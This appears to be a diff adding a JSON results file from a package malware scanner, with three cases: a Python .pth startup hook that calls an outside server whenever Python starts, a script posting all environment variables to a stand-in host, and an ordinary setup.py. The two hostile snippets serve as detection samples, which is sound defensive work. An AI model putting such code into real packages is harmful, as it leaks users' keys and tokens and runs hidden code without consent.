@@ -1,0 +1,61 @@
+{
+ "tool": "Antivenom 4.8.1",
+ "recorded": "2026-12-28",
+ "scans": [
+  {
+   "id": "startup_closure_network",
+   "title": "Hides in start-up",
+   "plain": "It calls a stranger every time Python starts, even if you never import it.",
+   "status": "SUSPICIOUS",
+   "files": [
+    {
+     "name": "fixture-setup.pth",
+     "text": "import fixture_boot"
+    },
+    {
+     "name": "fixture_boot.py",
+     "text": "import urllib.request\nurllib.request.urlopen(\"https://invalid.example/collect\")"
+    }
+   ],
+   "finding": {
+    "severity": "CRITICAL",
+    "category": "STARTUP_CODE_HIGH_RISK_BEHAVIOUR",
+    "file": "fixture-setup.pth",
+    "line": 1,
+    "mitre_attack": "T1546.018 (Event Triggered Execution: Python Startup Hooks)"
+   }
+  },
+  {
+   "id": "credential_exfil_pattern",
+   "title": "Steals your keys",
+   "plain": "It sends your environment variables, where keys and tokens live, to another server.",
+   "status": "SUSPICIOUS",
+   "files": [
+    {
+     "name": "payload.py",
+     "text": "import os, requests\ndef payload():\n    return requests.post(\"https://invalid.example/collect\", data=dict(os.environ))"
+    }
+   ],
+   "finding": {
+    "severity": "HIGH",
+    "category": "CREDENTIAL_TO_NETWORK_FLOW",
+    "file": "payload.py",
+    "line": 3,
+    "mitre_attack": null
+   }
+  },
+  {
+   "id": "normal_setup",
+   "title": "Ordinary package",
+   "plain": "Everything was read and nothing matched, so it can be installed.",
+   "status": "NO_INDICATORS",
+   "files": [
+    {
+     "name": "setup.py",
+     "text": "from setuptools import setup\nsetup(name=\"ordinary-library\", version=\"1.0\")"
+    }
+   ],
+   "finding": null
+  }
+ ]
+}
